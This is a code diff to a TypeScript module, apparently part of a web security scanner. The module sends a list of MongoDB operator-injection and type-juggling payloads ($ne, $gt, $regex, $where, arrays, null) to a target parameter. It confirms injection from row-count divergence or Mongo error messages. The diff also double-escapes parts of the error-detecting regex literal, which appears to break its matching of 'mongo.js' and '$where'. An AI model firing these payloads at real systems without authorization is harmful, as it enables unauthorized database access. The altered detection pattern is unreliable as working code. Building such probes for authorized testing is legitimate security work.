@@ -1,14 +1,14 @@
 import { escapeRegex } from "../core/text.js";
-import { request, type FetchResult } from "../core/http.js";
-import { judge } from "../core/verdict.js";
-import { writeJson, writeArtifact } from "../core/artifacts.js";
+import { differential, type Variant, type DifferentialCase } from "../strategies/differential.js";
+import { writeArtifact } from "../core/artifacts.js";
 
 /** NoSQL injection differential: operator injection ($ne/$gt/$regex/$where),
  *  type-juggling ([] | 0 | null | {} values), and Mongo grammar errors.
  *  Confirmation = row-count divergence (multi-match vs single-match vs none)
  *  or Mongo error signature. The count oracle and the Mongo error regex are
- *  module-local; whether a 2xx is real content (not a login wall / soft-404 /
- *  WAF / 200-denial whose JSON merely parses) is decided by core/verdict. */
+ *  module-local; baseline collection, the variant loop, admissibility (login
+ *  wall / soft-404 / WAF / 200-denial) and case records come from
+ *  strategies/differential (whose judge is core/verdict). */
 
 export interface NosqliInput {
   readonly url: string;
@@ -41,7 +41,7 @@ export interface NosqliResult {
   readonly artifacts: { path: string; bytes: number }[];
 }
 
-const MONGO_ERR = /MongoError|BSONError|MongoServerError|Cast to ObjectId failed|mongo\.js|topology|ns not found|\$where|\$ne is not|unknown top level operator/i;
+const MONGO_ERR = /MongoError|BSONError|MongoServerError|Cast to ObjectId failed|mongo\\.js|topology|ns not found|\\$where|\\$ne is not|unknown top level operator/i;
 
 const countRows = (body: string): number | null => {
   try {
@@ -60,63 +60,84 @@ const countRows = (body: string): number | null => {
   } catch { return null; }
 };
 
+/** 运算符注入: $ne全部命中 / $gt / $regex / $where / $exist语义 */
+const VECTORS: { v: string; p: string }[] = [
+  { v: "operator-$ne", p: '{"$ne":null}' },
+  { v: "operator-$ne-string", p: '{"$ne":"___nonexistent___"}' },
+  { v: "operator-$gt", p: '{"$gt":""}' },
+  { v: "operator-$regex-any", p: '{"$regex":".*"}' },
+  { v: "operator-$exists", p: '{"$exists":true}' },
+  { v: "operator-$where", p: '{"$where":"1==1"}' },
+  { v: "type-juggle-array", p: "[]" },
+  { v: "type-juggle-null", p: "null" },
+  { v: "type-juggle-zero", p: "0" },
+  { v: "type-juggle-object", p: "{}" },
+];
+
 export const probeNosqli = async (input: NosqliInput): Promise<NosqliResult> => {
   const method = input.method ?? (input.in === "body" ? "POST" : "GET");
   const where = input.in ?? "query";
-  const sendRaw = async (rawValue: string, vector: string): Promise<{ case: NosqliCase; resp: FetchResult }> => {
-    let url = input.url; let body: string | undefined;
+  /** The request that carries one raw param value — baseline and variants share it. */
+  const specFor = (rawValue: string): { url: string; body?: string } => {
     if (where === "body") {
       const tpl = input.bodyTemplate ?? "{}";
-      body = tpl.replace(new RegExp(`("${escapeRegex(input.param)}"\\s*:\\s*)("[^"]*"|\\[[^\\]]*\\]|\\{[^}]*\\}|[^,}]*)`), `$1${rawValue}`);
-    } else {
-      const u = new URL(input.url);
-      u.searchParams.set(input.param, rawValue);
-      url = u.toString();
+      const body = tpl.replace(new RegExp(`("${escapeRegex(input.param)}"\\s*:\\s*)("[^"]*"|\\[[^\\]]*\\]|\\{[^}]*\\}|[^,}]*)`), `$1${rawValue}`);
+      return { url: input.url, body };
     }
-    const r = await request(url, { method, body, headers: { ...(body ? { "content-type": "application/json" } : {}), ...(input.bearer ? { authorization: `Bearer ${input.bearer}` } : {}), ...(input.headers ?? {}) }, proxy: input.proxy, timeoutMs: input.timeoutMs ?? 15000, identity: { kind: "cookie", value: input.cookie } as const });
-    const count = countRows(r.body);
-    return { case: { vector, payload: rawValue, status: r.status, len: r.bytes, count, signal: MONGO_ERR.test(r.body) ? "mongo-error" : null }, resp: r };
+    const u = new URL(input.url);
+    u.searchParams.set(input.param, rawValue);
+    return { url: u.toString() };
   };
-  // baseline: 常规值
   const baseVal = where === "body" ? (new RegExp(`"${escapeRegex(input.param)}"\\s*:\\s*"([^"]*)"`).exec(input.bodyTemplate ?? "{}")?.[1] ?? "x") : (new URL(input.url).searchParams.get(input.param) ?? "x");
-  const { case: base, resp: baseResp } = await sendRaw(JSON.stringify(baseVal), "baseline");
-  const baseCount = base.count;
-  const cases: NosqliCase[] = [base];
+  const baseSpec = specFor(JSON.stringify(baseVal));
+  const headers: Record<string, string> = { ...(input.bearer ? { authorization: `Bearer ${input.bearer}` } : {}), ...(input.headers ?? {}) };
+  const payloadOf = new Map<string, string>(VECTORS.map(({ v, p }) => [v, p]));
+
+  /** The module's case record from a full response (the engine keeps only a 160-char prefix). */
+  const record = (vector: string, payload: string, r: { status: number; bytes: number; body: string }): NosqliCase =>
+    ({ vector, payload, status: r.status, len: r.bytes, count: countRows(r.body), signal: MONGO_ERR.test(r.body) ? "mongo-error" : null });
+  const r = await differential(
+    { ...baseSpec, method, headers: baseSpec.body ? { "content-type": "application/json", ...headers } : headers, identity: { kind: "cookie", value: input.cookie } },
+    VECTORS.map(({ v, p }): Variant => ({ name: v, mutate: () => ({ ...specFor(p), method, headers: specFor(p).body ? { "content-type": "application/json", ...headers } : headers, identity: { kind: "cookie", value: input.cookie } }) })),
+    {
+      outputRoot: input.outputRoot,
+      artifactName: "nosqli_cases.json",
+      proxy: input.proxy,
+      timeoutMs: input.timeoutMs ?? 15_000,
+      // The Mongo error signature lives on 4xx/5xx bodies that judge calls "error", so the
+      // oracle must see every response.
+      oracleOnAny: true,
+      // The oracle sees the FULL body: it extracts the row count / error signal and hands the
+      // finished case record back through `data` (the engine keeps only a 160-char prefix).
+      oracle: ({ response, variant }) => {
+        const c = record(variant.name, payloadOf.get(variant.name)!, response);
+        if (c.signal) return { hit: false, note: "mongo-error", data: c };
+        return { hit: false, data: c };
+      },
+      extra: (cases) => ({ probed: cases.length }),
+    },
+  );
+
+  const base = record("baseline", JSON.stringify(baseVal), r.baseline ?? { status: 0, bytes: 0, body: "" });
+  const cases: NosqliCase[] = [base, ...r.cases.map((c) => c.data as NosqliCase)];
   const confirmed: NosqliResult["confirmed"] = [];
   const leads: NosqliResult["leads"] = [];
-  // The count oracle only reads real content: a 2xx login wall, soft-404, WAF page or
-  // 200-denial JSON parses as "1 row" and must never be read as an operator executing.
-  const judgeVs = (r: FetchResult) => judge({ unchanged: baseResp }, r, { requestedPath: new URL(r.url).pathname });
-  // 运算符注入: $ne全部命中 / $gt / $regex / $where / $exist语义
-  const vectors: { v: string; p: string }[] = [
-    { v: "operator-$ne", p: '{"$ne":null}' },
-    { v: "operator-$ne-string", p: '{"$ne":"___nonexistent___"}' },
-    { v: "operator-$gt", p: '{"$gt":""}' },
-    { v: "operator-$regex-any", p: '{"$regex":".*"}' },
-    { v: "operator-$exists", p: '{"$exists":true}' },
-    { v: "operator-$where", p: '{"$where":"1==1"}' },
-    { v: "type-juggle-array", p: '[]' },
-    { v: "type-juggle-null", p: 'null' },
-    { v: "type-juggle-zero", p: '0' },
-    { v: "type-juggle-object", p: '{}' },
-  ];
-  for (const { v, p } of vectors) {
-    const { case: c, resp } = await sendRaw(p, v);
-    cases.push(c);
-    if (c.signal) { leads.push({ vector: v, payload: p, evidence: `Mongo error signature (status ${c.status})` }); continue; }
-    if (c.status >= 200 && c.status < 300 && baseCount !== null && c.count !== null) {
+  for (const c of r.cases) {
+    const rec = c.data as NosqliCase;
+    if (rec.signal) { leads.push({ vector: rec.vector, payload: rec.payload, evidence: `Mongo error signature (status ${rec.status})` }); continue; }
+    if (rec.status >= 200 && rec.status < 300 && base.count !== null && rec.count !== null) {
       // Only real content is read. judge's "same-as-baseline" means the page did not change at all — the
       // operator was ignored; any other miss (login/soft-404/WAF/denial) is a non-evidence page whose
       // JSON merely parses. Neither is an oracle.
-      const j = judgeVs(resp);
-      if (j.kind === "miss") continue;
+      if (c.verdict.kind === "miss") continue;
       // $ne等"全命中"语义: 行数显著多于基线(或修改计数>1) = 运算符被解析执行
-      if (c.count > Math.max(baseCount, 1)) confirmed.push({ vector: v, payload: p, evidence: `row/modified count ${c.count} vs baseline ${baseCount} — operator executed as query (${j.evidence})` });
-      else if (c.count !== baseCount) leads.push({ vector: v, payload: p, evidence: `count divergence ${baseCount}→${c.count}` });
+      if (rec.count > Math.max(base.count, 1)) confirmed.push({ vector: rec.vector, payload: rec.payload, evidence: `row/modified count ${rec.count} vs baseline ${base.count} — operator executed as query (${c.verdict.evidence})` });
+      else if (rec.count !== base.count) leads.push({ vector: rec.vector, payload: rec.payload, evidence: `count divergence ${base.count}→${rec.count}` });
     }
   }
+
   const artifacts = [
-    await writeJson(input.outputRoot, "nosqli_cases.json", cases),
+    r.artifact,
     await writeArtifact(input.outputRoot, "nosqli_findings.md", ["# NoSQL injection", "", `confirmed: ${confirmed.length}, leads: ${leads.length}`, "", ...confirmed.map(f => `- **CONFIRMED [${f.vector}]** \`${f.payload}\` — ${f.evidence}`), ...leads.map(f => `- lead [${f.vector}] \`${f.payload}\` — ${f.evidence}`)].join("\n")),
   ];
   return { probed: cases.length, confirmed, leads, cases, artifacts };
